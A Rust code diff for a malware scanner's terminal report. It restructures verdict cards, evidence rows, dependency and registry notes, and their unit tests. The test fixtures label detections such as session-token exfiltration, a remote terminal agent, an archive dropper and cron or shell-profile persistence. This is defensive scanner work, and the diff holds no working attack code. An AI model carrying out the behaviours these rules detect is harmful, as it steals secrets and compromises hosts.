-    for pkg in notable.iter().take(3) {
-        let file = *by_id.get(&pkg.id)?;
-        if let Some(mut finding) = terminal_top_traits(&[file], row_floor(pkg.decision.class, None))
-            .into_iter()
-            .next()
-        {
-            let path = terminal_safe_text(&package_display_path(&file.path));
-            finding.location = finding
-                .location
-                .strip_prefix("line ")
-                .map_or_else(|| path.clone(), |line| format!("{path}:{line}"));
-            traits.push(finding);
+    /// The artifact at `path`. Nothing is read yet, and a path that names
+    /// no file (a package scanned by its coordinate) reads as nothing.
+    pub(crate) fn new(path: &'a Path) -> Self {
+        Self {
+            path,
+            whole: OnceCell::new(),
+            members: OnceCell::new(),
         }
     }
-    out.push_str(&output::terminal_trait_rows(&traits, terminal_width()));
-    out.push('\n');
-    let additional = notable.len().saturating_sub(traits.len());
-    let clean = total.saturating_sub(notable.len());
-    let mut omitted = Vec::new();
-    if additional > 0 {
-        let noun = if additional == 1 { "file" } else { "files" };
-        omitted.push(format!("{additional} additional affected {noun}"));
+
+    /// What is at the place `finding` names: its line, beside what that
+    /// line decodes to when it is encoded, or for a binary its bytes. `None`
+    /// when the answer names no place, or the place cannot be read: a member
+    /// of a nested archive, a file this machine does not hold.
+    pub(crate) fn excerpt(&self, finding: &crate::hopper::Finding) -> Option<Line> {
+        let at = usize::try_from(finding.off?).ok()?;
+        let first = finding.line.map(|_| 1);
+        let readable = || {
+            std::fs::metadata(self.path)
+                .is_ok_and(|meta| meta.is_file() && meta.len() <= Self::MAX_READ)
+        };
+        let mut line = match finding.file.as_deref().filter(|file| !file.is_empty()) {
+            None => {
+                let whole = self
+                    .whole
+                    .get_or_init(|| readable().then(|| std::fs::read(self.path).ok()).flatten());
+                excerpt_at(whole.as_deref()?, at, first, 0)?
+            }
+            Some(member) => {
+                let members = self.members.get_or_init(|| {
+                    readable()
+                        .then(|| cleave::ArchiveMembers::open(self.path).ok().flatten())
+                        .flatten()
+                });
+                let data = members.as_ref()?.member(member).ok().flatten()?;
+                excerpt_at(&data, at, first, 0)?
+            }
+        };
+        line.decoded = decoded_literal(&line.text).filter(|_| line.number.is_some());
+        Some(line)
     }
-    if clean > 0 {
-        let noun = if clean == 1 { "file" } else { "files" };
-        omitted.push(format!("{clean} clean {noun} omitted"));
-    }
-    if !omitted.is_empty() {
-        let _ = write!(out, "\n {}\n", omitted.join(" · "));
-    }
-    Some(out)
 }
 
-/// Render a multi-package archive as a stack of independent verdict cards.
-///
-/// A "grab-bag" archive — several unrelated packages zipped together — is badly
-/// served by one inherited verdict over a flat member list: it collapses N
-/// distinct malicious packages into a single `HOSTILE` line and buries which
-/// file is which. Instead each top-level package inside the archive that scored
-/// suspicious+ on its own is framed as its own card (verdict stamp, package
-/// name, its findings), clearly nested under the archive banner. The archive's
-/// own card is added only when it carries a hostile finding of its own (see
-/// [`archive_own_rows`]).
-///
-/// `None` (fall back to the single-card render) when the archive holds fewer
-/// than two independently-notable packages — an ordinary single-package scan is
-/// better as the one classic card.
-fn render_archive_cards(
+/// Where each newline of `data` sits.
+fn newlines(data: &[u8]) -> impl Iterator<Item = usize> + '_ {
+    data.iter()
+        .enumerate()
+        .filter(|(_, byte)| **byte == b'\n')
+        .map(|(at, _)| at)
+}
+
+/// The terminal result card for the artifact whose own files are `files`
+/// (the first is its root): what it is, what it is judged to be and why,
+/// its digest, its strongest rules beneath the lines they matched, and
+/// `dependencies`, the cards of what it fetched, nested under it.
+pub(super) fn terminal_card(
     files: &[&FileAnalysis],
     head: &CardHead<'_>,
     members: &MemberEvals,
-) -> Option<String> {
-    let by_id: HashMap<u32, &FileAnalysis> = files.iter().map(|f| (f.id, *f)).collect();
-    let packages = ranked_packages(files, members);
-    let notable: Vec<&Package> = packages
-        .iter()
-        .filter(|p| p.decision.class >= Classification::Suspicious)
-        .collect();
-
-    // Fall back to the single classic card unless this is genuinely a grab-bag
-    // (two or more independently-notable packages).
-    if notable.len() < 2 {
-        return None;
-    }
-
-    // ── Banner: verdict rule → 📦 name · TYPE · size → hash ──
-    let mut out = card_head(files, head, true);
-    if let Some(interp) = output::terminal_interpretation(head.interpretation)
-        .or_else(|| head.uplink_reason.map(output::terminal_uplink_reason))
-    {
-        out.push_str(&interp);
-        out.push('\n');
-    }
-
-    // Ordinary archive members are files, not independent packages. Keep their
-    // strongest findings in one aligned grid; reserve cards for nested
-    // containers. The archive-level verdict may be inherited from these same
-    // members, so it must not force the package-card layout.
-    if notable.iter().all(|pkg| {
-        pkg.members.len() == 1
-            && by_id
-                .get(&pkg.id)
-                .is_some_and(|file| decoded_region_display_path(&file.path).is_none())
-    }) {
-        return member_grid(out, &notable, packages.len(), &by_id);
-    }
-
-    // Decoded regions are children of the named artifact, not sibling packages.
-    // Give them a compact branch tree; real archive members retain the stronger
-    // package cards used for grab-bag archives.
-    let embedded_tree = notable.iter().all(|pkg| {
-        by_id
-            .get(&pkg.id)
-            .is_some_and(|file| decoded_region_display_path(&file.path).is_some())
-    });
-
-    // The root's own conclusion belongs directly beneath the root metadata in a
-    // decoded tree. A second card repeating the root filename would imply a
-    // sibling object where none exists.
-    if let Some(root) = files.first().copied()
-        && let Some(rows) = archive_own_rows(files, root)
-    {
-        if embedded_tree {
-            out.push_str(&rows);
-            out.push('\n');
-        } else {
-            out.push('\n');
-            out.push_str(&output::terminal_card(
-                head.decision.class,
-                head.label,
-                &root.file_type,
-                root.size,
-                &rows,
-            ));
-        }
-    }
-
-    // One independently notable child per card or branch, worst first.
-    for (index, pkg) in notable.iter().enumerate() {
-        let file = by_id.get(&pkg.id);
-        let name = file.map_or_else(String::new, |f| package_display_path(&f.path));
-        let ptype = file.map_or("", |f| f.file_type.as_str());
-        let psize = file.map_or(0, |f| f.size);
-        // Rank over every member in the package, then spend exactly three rows
-        // on its strongest distinct traits. A large package reads like one
-        // artifact instead of a transcript of its member traversal. `members`
-        // is in report order, so the package's root still leads.
-        let package: Vec<&FileAnalysis> = pkg
-            .members
-            .iter()
-            .filter_map(|id| by_id.get(id).copied())
-            .collect();
-        let rows = output::terminal_trait_rows(
-            &terminal_top_traits(&package, row_floor(pkg.decision.class, None)),
-            terminal_width().saturating_sub(2),
-        );
-        if embedded_tree {
-            let last = index + 1 == notable.len();
-            out.push_str(&output::terminal_embedded_branch(
-                pkg.decision.class,
-                &name,
-                ptype,
-                psize,
-                &rows,
-                last,
-            ));
-        } else {
-            out.push('\n');
-            out.push_str(&output::terminal_card(
-                pkg.decision.class,
-                &name,
-                ptype,
-                psize,
-                &rows,
-            ));
-        }
-    }
-
-    // Note quiet packages omitted from the detailed cards.
-    let omitted = packages.len().saturating_sub(notable.len());
-    if omitted > 0 {
-        let plural = if omitted == 1 { "package" } else { "packages" };
-        let note = format!("{omitted} clean {plural} not shown");
-        let _ = writeln!(out, "\n {}", output::fg(output::palette().dim, &note));
-    }
-
-    while out.ends_with("\n\n") {
-        out.pop();
-    }
-    Some(out)
-}
-
-/// Every top-level package inside the archive (each depth-1 member and the
-/// files beneath it), worst first. A package's verdict is the worst
-/// independent verdict among its files — exactly how a first-hand scan of that
-/// package alone would resolve. A package with no evaluated file is left out.
-fn ranked_packages(files: &[&FileAnalysis], members: &MemberEvals) -> Vec<Package> {
-    let roots: Vec<(u32, &str)> = files
-        .iter()
-        .filter(|f| f.depth == 1)
-        .map(|f| (f.id, f.path.as_str()))
-        .collect();
-    let mut members_of: BTreeMap<u32, Vec<u32>> = BTreeMap::new();
-    for file in files {
-        if let Some(pkg) = top_package_id(file, &roots) {
-            members_of.entry(pkg).or_default().push(file.id);
-        }
-    }
-    let mut packages: Vec<Package> = members_of
-        .into_iter()
-        .filter_map(|(pkg, package_members)| {
-            let decision = package_members
-                .iter()
-                .filter_map(|id| members.get(&u64::from(*id)).map(EmbeddedFile::decision))
-                .reduce(graver)?;
-            Some(Package {
-                id: pkg,
-                decision,
-                members: package_members,
-            })
-        })
-        .collect();
-    // Worst first, so the reader meets the most dangerous package immediately.
-    packages.sort_by(|a, b| worst_first(&a.decision, &b.decision).then(a.id.cmp(&b.id)));
-    packages
-}
-
-/// The trait rows for what the archive `root` says on its own, or `None` when
-/// it carries no hostile finding of its own.
-///
-/// A root finding is the archive's own when it is non-inherited (native to the
-/// container — no `src` child pointing into a member) *and* native to nothing
-/// below it: a trait that also fired natively on some member (a package's own
-/// atomic trait re-evaluated at container scope, or a composite native to one
-/// package's container node) is that member's story, already told by its
-/// card. What survives is genuinely the archive's own — an atomic match on the
-/// container's own bytes, or a composite that spans packages and so is native
-/// to no single one. This mirrors cleave's own "native deeper down belongs to
-/// the member" rule.
-fn archive_own_rows(files: &[&FileAnalysis], root: &FileAnalysis) -> Option<String> {
-    let member_native: HashSet<&str> = files
-        .iter()
-        .filter(|f| f.depth > 0)
-        .flat_map(|f| {
-            f.findings
-                .iter()
-                .filter(|x| x.src.is_none())
-                .map(|x| x.id.as_str())
-        })
-        .collect();
-    let is_archive_own = |f: &Finding| f.src.is_none() && !member_native.contains(f.id.as_str());
-    if !root
-        .findings
-        .iter()
-        .any(|f| f.crit >= Criticality::Hostile && is_archive_own(f))
-    {
-        return None;
-    }
-    // The archive's own findings, and the member files their cross-package
-    // trails point at — the members must stay in the view so those `↳` legs
-    // resolve to real paths, but only the root's findings block is kept.
-    let own: HashSet<&str> = root
-        .findings
-        .iter()
-        .filter(|f| is_archive_own(f))
-        .map(|f| f.id.as_str())
-        .collect();
-    let referenced: HashSet<u32> = own
-        .iter()
-        .filter_map(|id| root.composite_sources.get(*id))
-        .flatten()
-        .map(|s| s.file)
-        .collect();
-    let mut own_root = root.clone();
-    own_root.findings.retain(|f| own.contains(f.id.as_str()));
-    let view: Vec<&FileAnalysis> = files
-        .iter()
-        .filter(|f| f.id == root.id || referenced.contains(&f.id))
-        .map(|&f| if f.id == root.id { &own_root } else { f })
-        .collect();
-    let rows = output::terminal_trait_rows(
-        &terminal_top_traits(&view, Criticality::Notable),
-        terminal_width().saturating_sub(2),
+    dependencies: Vec<Card>,
+) -> String {
+    let root = files.first().copied();
+    let verdict = head.decision.class;
+    // The filters are built from reviews: a file they hold bad is labelled.
+    let labelled_bad = head.bloom_mark.is_some_and(BloomMark::is_known_bad);
+    let mut card = Card::new(
+        Verdict::of(head.decision, head.review, head.settled, labelled_bad),
+        head.label,
     );
-    (!rows.trim().is_empty()).then_some(rows)
+    card.identity = root
+        .and_then(|root| terminal_identity_summary(root, head.label))
+        .unwrap_or_default();
+    head.sha256.clone_into(&mut card.sha256);
+    card.notes.extend(head.provenance.registry.clone());
+    if labelled_bad && verdict == Classification::Benign {
+        card.notes.push("labelled malware".to_owned());
+    }
+
+    // A verdict Uplink lowered to benign keeps only a hostile rule: the one
+    // thing that still argues with the line above it.
+    let overruled = head.overruled();
+    let floor = if overruled {
+        Criticality::Hostile
+    } else {
+        Criticality::Suspicious
+    };
+    card.evidence = evidence(files, floor);
+    // A verdict a member reached with no rule to show for it still says
+    // which member: somewhere to look.
+    if !card.has_traits()
+        && head.own < verdict
+        && let Some(root) = root
+    {
+        card.evidence = files
+            .iter()
+            .filter(|file| {
+                members
+                    .get(&u64::from(file.id))
+                    .is_some_and(|member| member.classification >= verdict)
+            })
+            .map(|file| evidence_path(root, &file.path))
+            .filter(|path| !path.is_empty())
+            .take(MAX_FLAGGED)
+            .map(|path| Evidence {
+                path,
+                traits: Vec::new(),
+            })
+            .collect();
+    }
+
+    // What this run fetched leads; what Uplink cites follows, unless this
+    // run already shows it.
+    // Only what no rule here produces is cited: nothing of it has a place.
+    card.cite(head.citations, &|_| None);
+    let cited = std::mem::replace(&mut card.nested, dependencies);
+    for reference in cited {
+        if !card
+            .nested
+            .iter()
+            .any(|nested| nested.name == reference.name)
+        {
+            card.nested.push(reference);
+        }
+    }
+    if head.bloom_mark == Some(BloomMark::Sighted) {
+        card.verdict.feeds.get_or_insert(0);
+    }
+    let unlisted = card.nested.len().saturating_sub(MAX_NESTED);
+    card.nested.truncate(MAX_NESTED);
+
+    let said = head.said();
+    // Uplink's sentence comes with no grade, so beside a rule shown here it
+    // could as easily argue with the verdict as explain it: the rule leads.
+    // Where Uplink lowered the verdict, its sentence is why, and an
+    // interpretation made here is of the analysis Uplink overruled.
+    let ungraded = head.interpretation.is_none()
+        && card.has_traits()
+        && head.settled != Some(Settled::Lowered);
+    let said = if overruled {
+        head.uplink_reason
+    } else {
+        said.filter(|_| !ungraded)
+    };
+    card.conclude(verdict, said, head.settled.is_some() || labelled_bad);
+    match unlisted {
+        0 => {}
+        1 => card.trailer.push("1 more flagged dependency".to_owned()),
+        n => card.trailer.push(format!("{n} more flagged dependencies")),
+    }
+    output::card::render(&card, terminal_width())
 }
 
-/// Collapse cleave's decoded-region path duplication for display. A region
-/// decoded out of a member (a unicode-escape/base64 blob) is pathed as
+/// Collapse cleave's decoded-region path duplication. A region decoded out
+/// of a member (a unicode-escape/base64 blob) is pathed as
 /// `…!!MEMBER!!MEMBER##encoding@off` — the member repeats around the archive
-/// delimiter — which renders as an alarming doubled path. When the segment
-/// before `##` is immediately preceded by an identical `!!MEMBER`, drop the
-/// duplicate so it reads as `MEMBER##encoding@off`. A no-op for any other path.
+/// delimiter. When the segment before `##` is immediately preceded by an
+/// identical `!!MEMBER`, drop the duplicate so it reads as
+/// `MEMBER##encoding@off`. A no-op for any other path.
 fn collapse_decoded_dup(path: &str) -> Cow<'_, str> {
-    let Some(enc) = path.rfind("##") else {
+    let Some((head, tail)) = path.rsplit_once(ENCODING_DELIMITER) else {
         return Cow::Borrowed(path);
     };
-    let (head, tail) = path.split_at(enc);
     // The last archive segment before the encoding marker, and everything before
     // it. If that preceding text ends with an identical `!!<segment>`, the member
     // is doubled — keep one copy.
@@ -900,79 +866,38 @@ fn collapse_decoded_dup(path: &str) -> Cow<'_, str> {
                 .strip_suffix(seg)
                 .is_some_and(|before| before.ends_with(ARCHIVE_DELIMITER)))
     {
-        return Cow::Owned(format!("{rest}{tail}"));
+        return Cow::Owned(format!("{rest}{ENCODING_DELIMITER}{tail}"));
     }
     Cow::Borrowed(path)
 }
 
-/// Turn cleave's decoded-region suffix into a compact relationship label.
-/// The parent artifact already owns its filename in the summary, so a direct
-/// child reads `embedded base64 @ 11096`; a decoded archive member retains only
-/// the useful member leaf: `install.js · embedded unicode escape @ 20`.
-fn decoded_region_display_path(path: &str) -> Option<String> {
-    let path = collapse_decoded_dup(path);
-    let (parent, region) = path.rsplit_once("##")?;
-    let (encoding, offset) = region.rsplit_once('@')?;
-    if encoding.is_empty() || offset.is_empty() {
-        return None;
-    }
-    let encoding = terminal_safe_text(&encoding.replace('-', " "));
-    let offset = terminal_safe_text(offset);
-    if encoding.is_empty() || offset.is_empty() {
-        return None;
-    }
-    let decoded = format!("embedded {encoding} @ {offset}");
-    if parent.contains(ARCHIVE_DELIMITER) {
-        let member = terminal_finding_path(parent);
-        if !member.is_empty() {
-            return Some(format!("{member} \u{00b7} {decoded}"));
-        }
-    }
-    Some(decoded)
+/// How a dependency's card sorts among its siblings.
+#[derive(Clone, Copy)]
+enum Standing {
+    /// The model graded the fetched bytes.
+    Graded(Decision),
+    /// The bytes landed, but the model could not grade them.
+    Ungraded,
+    /// No bytes landed; the registry record itself flags the package.
+    Registry,
 }
 
-/// The path of a package relative to the root archive: everything after the
-/// first archive delimiter, deeper nesting shown as `/`. `demo.zip!!a.tgz` →
-/// `a.tgz`; a bare root path is returned as-is.
-fn package_display_path(path: &str) -> String {
-    if let Some(decoded) = decoded_region_display_path(path) {
-        return decoded;
-    }
-    path.split_once(ARCHIVE_DELIMITER).map_or_else(
-        || path.to_string(),
-        |(_, m)| m.replace(ARCHIVE_DELIMITER, "/"),
-    )
-}
-
-/// One dependency's branch in a card's tree.
-struct DependencyBranch {
-    status: DependencyStatus,
-    locator: String,
-    location: String,
-    body: String,
-}
-
-/// The human-facing account of what a scan fetched: a branch for each
-/// dependency worth a look — graded suspicious or hostile, or carrying a
-/// suspicious finding however it graded — and for each package whose registry
-/// record flags it (pulled, or held for security) though no bytes landed,
-/// worst first under one `Dependencies` heading. Each branch is a single line
-/// — verdict, locator, where it was declared — over the few rows that explain
-/// it, provenance before findings. `None` when no dependency qualifies.
+/// The cards of what a scan fetched, to nest under the artifact that asked
+/// for it: one for each dependency worth a look — graded suspicious or
+/// hostile, or carrying a suspicious finding however it graded — and for
+/// each package whose registry record flags it (pulled, or held for
+/// security) though no bytes landed. Worst first; fetch order among equals.
 ///
-/// Nothing is footnoted for the dependencies that stayed quiet. Their count
-/// says nothing at the decision point — the streamed fetch summary already
-/// reports how many were retrieved — and a section that ends by naming what it
+/// Nothing is said of the dependencies that stayed quiet. Their count says
+/// nothing at the decision point, and a section that ends by naming what it
 /// declined to show reads as withheld evidence rather than a clean pass.
-pub(super) fn render_terminal_fetch_context(
+pub(super) fn dependency_cards(
     fetched: Fetched<'_>,
     report: &cleave::AnalysisReport,
     index: &ReportIndex<'_>,
     cleared: bool,
-) -> Option<String> {
-    let width = terminal_width().min(output::MAX_ROW_WIDTH);
-    let rows_width = width.saturating_sub(output::BRANCH_STEM_WIDTH);
-    let mut branches = Vec::new();
+) -> Vec<Card> {
+    let mut cards: Vec<(Standing, Card)> = Vec::new();
 
     for subject in fetched_subjects(fetched, index) {
         // A severe static finding remains an issue even when the model grades
@@ -994,43 +919,49 @@ pub(super) fn render_terminal_fetch_context(
                     || subject.registry.is_some_and(|r| r.file_id == file.id)
             })
             .collect();
-        let floor = verdict.map_or(Criticality::Suspicious, |v| row_floor(v.class, None));
-        let traits = terminal_top_traits(&view, floor);
-        let mut body = String::new();
-        // A suspicious or hostile branch whose listed findings all fall short
-        // of it names the member the model flagged, so the verdict points
-        // somewhere a reader can look.
-        let needed = match verdict.map(|v| v.class) {
-            Some(Classification::Hostile) => Some(Criticality::Hostile),
-            Some(Classification::Suspicious) => Some(Criticality::Suspicious),
-            Some(Classification::Benign) | None => None,
+        let mut card = Card::new(
+            verdict.map_or_else(
+                || Verdict::standing("Unrated"),
+                |decision| Verdict::of(&decision, None, None, false),
+            ),
+            display_locator(&rec.locator),
+        );
+        card.relation = match rec.kind {
+            filefacts::RefKind::Command => "install command",
+            filefacts::RefKind::UrlFetch => "download",
+            _ => "dependency",
         };
-        if let Some(needed) = needed
-            && !traits.iter().any(|t| t.criticality >= needed)
-            && let Some(member) = subject.deciding_member()
-        {
-            let reason = format!("model flags {}", member_display_path(&member.path));
-            push_reason(&mut body, &reason, rows_width);
-        }
-        if let Some(origin) = unusual_origin(rec) {
-            push_reason(&mut body, &origin, rows_width);
-        }
+        card.identity = declared_at(rec, index);
+        card.sha256 = rec.content_sha256.clone().unwrap_or_default();
+        card.notes.extend(unusual_origin(rec));
         let mut signals = Vec::new();
         if matches!(rec.outcome, fletch::fetch::Outcome::PinMismatch) {
             signals.push("checksum mismatch");
         }
         match subject.registry {
-            Some(registry) => push_registry_rows(&mut body, registry, signals, false, rows_width),
-            None if !signals.is_empty() => push_reason(&mut body, &signals.join(" · "), rows_width),
+            Some(registry) => card.notes.extend(registry_notes(registry, signals, false)),
+            None if !signals.is_empty() => card.notes.push(signals.join(" \u{b7} ")),
             None => {}
         }
-        push_rows(&mut body, &traits, rows_width);
-        branches.push(DependencyBranch {
-            status: verdict.map_or(DependencyStatus::Ungraded, DependencyStatus::Graded),
-            locator: display_locator(&rec.locator),
-            location: declared_at(rec, index),
-            body,
-        });
+        card.evidence = evidence(&view, Criticality::Suspicious);
+        let class = verdict.map_or(Classification::Benign, |v| v.class);
+        // A verdict no rule shown explains still names the member that
+        // reached it, so it points somewhere a reader can look.
+        if !card.has_traits()
+            && class >= Classification::Suspicious
+            && let Some(member) = subject.deciding_member()
+            && let Some(root) = view.first()
+        {
+            let path = evidence_path(root, &member.path);
+            if !path.is_empty() {
+                card.evidence.push(Evidence {
+                    path,
+                    traits: Vec::new(),
+                });
+            }
+        }
+        card.conclude(class, None, false);
+        cards.push((verdict.map_or(Standing::Ungraded, Standing::Graded), card));
     }
 
     for registry in registry_only(fetched) {
@@ -1039,10 +970,10 @@ pub(super) fn render_terminal_fetch_context(
         // hold. "Older than fetch age limit" and other benign states are not
         // findings, and showing them would bury the ones that are.
         let record = &registry.provenance.record;
-        let status = if record.security_hold == Some(true) {
-            "ON HOLD"
+        let word = if record.security_hold == Some(true) {
+            "On hold"
         } else if record.version_removed == Some(true) {
-            "REMOVED"
+            "Removed"
         } else {
             continue;
         };
@@ -1051,51 +982,28 @@ pub(super) fn render_terminal_fetch_context(
             .iter()
             .filter(|file| file.id == registry.file_id)
             .collect();
-        let mut body = String::new();
-        push_registry_rows(&mut body, registry, Vec::new(), true, rows_width);
-        push_rows(
-            &mut body,
-            &terminal_top_traits(&view, Criticality::Notable),
-            rows_width,
-        );
-        branches.push(DependencyBranch {
-            status: DependencyStatus::Registry(status),
-            locator: display_locator(&registry.locator),
-            location: String::new(),
-            body,
-        });
+        let mut card = Card::new(Verdict::standing(word), display_locator(&registry.locator));
+        card.relation = "dependency";
+        card.notes = registry_notes(registry, Vec::new(), true);
+        card.evidence = evidence(&view, Criticality::Suspicious);
+        cards.push((Standing::Registry, card));
     }
 
-    if branches.is_empty() {
-        return None;
-    }
     // Stable: fetch order holds among equals.
-    branches.sort_by(|a, b| branch_order(a.status, b.status));
-    let mut out = format!("\n{}\n", output::terminal_dependency_heading());
-    let last = branches.len() - 1;
-    for (i, branch) in branches.iter().enumerate() {
-        out.push_str(&output::terminal_dependency_branch(
-            branch.status,
-            &branch.locator,
-            &branch.location,
-            &branch.body,
-            i == last,
-            width,
-        ));
-    }
-    Some(out)
+    cards.sort_by(|(a, _), (b, _)| standing_order(*a, *b));
+    cards.into_iter().map(|(_, card)| card).collect()
 }
 
-/// Graded branches worst first, then those the model could not grade, then
-/// registry-only records.
-fn branch_order(a: DependencyStatus, b: DependencyStatus) -> std::cmp::Ordering {
-    use DependencyStatus::{Graded, Registry, Ungraded};
+/// Graded dependencies worst first, then those the model could not grade,
+/// then registry-only records.
+fn standing_order(a: Standing, b: Standing) -> std::cmp::Ordering {
+    use Standing::{Graded, Registry, Ungraded};
     use std::cmp::Ordering::{Equal, Greater, Less};
     match (a, b) {
         (Graded(a), Graded(b)) => worst_first(&a, &b),
-        (Graded(_), _) | (Ungraded, Registry(_)) => Less,
-        (_, Graded(_)) | (Registry(_), Ungraded) => Greater,
-        (Ungraded, Ungraded) | (Registry(_), Registry(_)) => Equal,
+        (Graded(_), _) | (Ungraded, Registry) => Less,
+        (_, Graded(_)) | (Registry, Ungraded) => Greater,
+        (Ungraded, Ungraded) | (Registry, Registry) => Equal,
     }
 }
 
@@ -1109,15 +1017,8 @@ fn display_locator(locator: &str) -> String {
         .map_or_else(|_| locator.to_owned(), |purl| purl.identity().to_string())
 }
 
-/// A member of a fetched payload or archive, by its path inside it.
-fn member_display_path(path: &str) -> String {
-    decoded_region_display_path(path).unwrap_or_else(|| {
-        terminal_safe_text(&collapse_decoded_dup(path).replace(ARCHIVE_DELIMITER, "/"))
-    })
-}
-
-/// Where a dependency was declared, for its branch's location column: the
-/// declaring file and, when a context window holds the reference, its line —
+/// Where a dependency was declared, beside its name: the declaring file
+/// and, when a context window holds the reference, its line —
 /// `Dockerfile:14`, or `line 14` in the scanned file itself.
 fn declared_at(rec: &FetchRecord, index: &ReportIndex<'_>) -> String {
     let Some(file) = rec
@@ -1165,18 +1066,17 @@ fn unusual_origin(rec: &FetchRecord) -> Option<String> {
         .map(|url| format!("served from {}", output::tty_text(url)))
 }
 
-/// The registry's account of a dependency as at most two reason rows: its
+/// The registry's account of a dependency as at most two notes: its
 /// standing (age, downloads, maintainers) and any warning signals on one,
-/// a deprecation notice on the other. `flags_in_status` drops the removal and
-/// security-hold signals a registry-only branch already names in its verdict
-/// slot. The registry and metadata URLs behind the record stay in the JSON.
-fn push_registry_rows(
-    out: &mut String,
+/// a deprecation notice on the other. `flags_in_verdict` drops the removal
+/// and security-hold signals a registry-only card already names as its
+/// verdict. The registry and metadata URLs behind the record stay in the
+/// JSON.
+fn registry_notes(
     registry: &DependencyRegistry,
     mut signals: Vec<&'static str>,
-    flags_in_status: bool,
-    width: usize,
-) {
+    flags_in_verdict: bool,
+) -> Vec<String> {
     let record = &registry.provenance.record;
     let mut parts = Vec::new();
     if let Some(age) = record.age_days {
@@ -1193,7 +1093,7 @@ fn push_registry_rows(
         };
         parts.push(format!("{maintainers} {noun}"));
     }
-    if !flags_in_status {
+    if !flags_in_verdict {
         if record.version_removed == Some(true) {
             signals.push("version removed");
         }
@@ -1211,32 +1111,18 @@ fn push_registry_rows(
         signals.push("install script");
     }
     parts.extend(signals.into_iter().map(str::to_owned));
+    let mut notes = Vec::new();
     if !parts.is_empty() {
-        push_reason(out, &parts.join(" \u{00b7} "), width);
+        notes.push(parts.join(" \u{00b7} "));
     }
-    if let Some(deprecated) = record.deprecated.as_deref() {
-        // Publisher-written text: escaped so a notice cannot drive the terminal.
-        push_reason(
-            out,
-            &format!("deprecated: {}", output::tty_text(deprecated)),
-            width,
-        );
-    }
-}
-
-/// Append one reason row (` ·   text`) fitted to `width` columns.
-fn push_reason(out: &mut String, text: &str, width: usize) {
-    /// Leading space + marker rail + gutter.
-    const PREFIX_WIDTH: usize = 5;
-    let text = output::elide(text, width.saturating_sub(PREFIX_WIDTH), output::Keep::Head);
-    let _ = writeln!(out, "{}", output::reason_line(&text));
-}
-
-/// Append a branch's finding rows, fitted to `width` columns.
-fn push_rows(out: &mut String, traits: &[TerminalTrait], width: usize) {
-    for row in output::terminal_trait_rows(traits, width).lines() {
-        let _ = writeln!(out, "{row}");
-    }
+    // Publisher-written text; the card escapes it like every other note.
+    notes.extend(
+        record
+            .deprecated
+            .as_deref()
+            .map(|notice| format!("deprecated: {notice}")),
+    );
+    notes
 }
 
 #[cfg(test)]
@@ -1260,8 +1146,24 @@ mod tests {
         serde_json::from_value(value).expect("valid terminal report fixture")
     }
 
+    /// What `evidence` shows for `report`: each file's path with the
+    /// descriptions of the rules under it.
+    fn shown(report: &cleave::AnalysisReport, floor: Criticality) -> Vec<(String, Vec<String>)> {
+        let files: Vec<&FileAnalysis> = report.files.iter().collect();
+        evidence(&files, floor)
+            .into_iter()
+            .map(|e| {
+                let rules = e.traits.into_iter().map(|t| t.description).collect();
+                (e.path, rules)
+            })
+            .collect()
+    }
+
+    /// A container's conclusion is shown under the member it drew from, the
+    /// member's own rules beside it, strongest first; the copy the container
+    /// inherited from that member is not a second finding.
     #[test]
-    fn terminal_hostile_trait_stops_global_selection() {
+    fn a_composite_is_shown_under_the_member_it_drew_from() {
         let report = terminal_report(serde_json::json!({
             "version": "3",
             "files": [
@@ -1287,86 +1189,330 @@ mod tests {
                 }
             ]
         }));
-
-        let traits = terminal_top_traits(
-            &report.files.iter().collect::<Vec<_>>(),
-            Criticality::Notable,
+        assert_eq!(
+            shown(&report, Criticality::Suspicious),
+            [(
+                "nested/agent.py".to_owned(),
+                vec![
+                    "Archive dropper".to_owned(),
+                    "Remote terminal agent".to_owned(),
+                    "Hides execution".to_owned(),
+                ]
+            )]
         );
-        assert_eq!(traits.len(), 1);
-        assert_eq!(traits[0].description, "Archive dropper");
-        assert_eq!(traits[0].location, "agent.py:42");
-        assert!(traits.iter().all(|t| t.description != "Inherited copy"));
+        // A card Uplink lowered keeps only what still argues with it.
+        assert_eq!(
+            shown(&report, Criticality::Hostile)[0].1,
+            ["Archive dropper", "Remote terminal agent"]
+        );
     }
 
+    /// A card shows three rules at most, never a notable one, and counts the
+    /// files whose rules it had no room for.
     #[test]
-    fn terminal_non_hostile_traits_still_fill_three_rows() {
+    fn a_card_shows_its_three_strongest_rules_and_counts_the_rest() {
+        let rule = |family: &str, desc: &str, crit: &str| serde_json::json!({"id": format!("{family}::one"), "desc": desc, "conf": 0.9, "crit": crit});
+        let member = |id: u32, name: &str, findings: serde_json::Value| {
+            serde_json::json!({"id": id, "path": format!("pkg.tgz!!{name}"), "depth": 1,
+                "file_type": "javascript", "sha256": name, "size": 8, "findings": findings})
+        };
         let report = terminal_report(serde_json::json!({
             "version": "3",
-            "files": [{
-                "id": 0, "path": "sample.bin", "depth": 0,
-                "file_type": "binary", "sha256": "root", "size": 10,
-                "findings": [
-                    {"id": "capabilities/network::one", "desc": "Contacts remote host", "conf": 0.99, "crit": "suspicious"},
-                    {"id": "evasion/packing::one", "desc": "Packed executable", "conf": 0.98, "crit": "suspicious"},
-                    {"id": "metadata/identity::one", "desc": "Unsigned identity", "conf": 0.97, "crit": "notable"},
-                    {"id": "metadata/toolchain::one", "desc": "Compiler metadata", "conf": 0.96, "crit": "notable"},
-                    {"id": "micro-behaviors/process/env::one", "desc": "Reads environment variables", "conf": 0.9, "crit": "notable",
-                     "evidence": [{"method": "string", "source": "raw", "value": "getenv", "offsets": [64]}]}
-                ]
-            }]
+            "files": [
+                {"id": 0, "path": "pkg.tgz", "depth": 0, "file_type": "npm", "sha256": "root", "size": 10,
+                 "findings": [rule("metadata/archive/layout", "Archive contains many members", "notable")]},
+                member(1, "a.js", serde_json::json!([
+                    rule("capabilities/network", "Contacts remote host", "suspicious"),
+                    rule("metadata/identity", "Unsigned identity", "notable"),
+                ])),
+                member(2, "b.js", serde_json::json!([
+                    rule("objectives/exfil/session", "Relays a session token", "hostile"),
+                ])),
+                member(3, "c.js", serde_json::json!([
+                    rule("evasion/packing", "Packed executable", "suspicious"),
+                ])),
+                member(4, "d.js", serde_json::json!([
+                    rule("objectives/persistence/cron", "Installs a cron job", "suspicious"),
+                ])),
+                member(5, "e.js", serde_json::json!([
+                    rule("objectives/persistence/rc", "Appends to a shell profile", "suspicious"),
+                ])),
+            ]
         }));
-
-        // The anchored notable fills the third row; the whole-file identity
-        // facts, more confident but pointing at no place, do not.
-        let traits = terminal_top_traits(
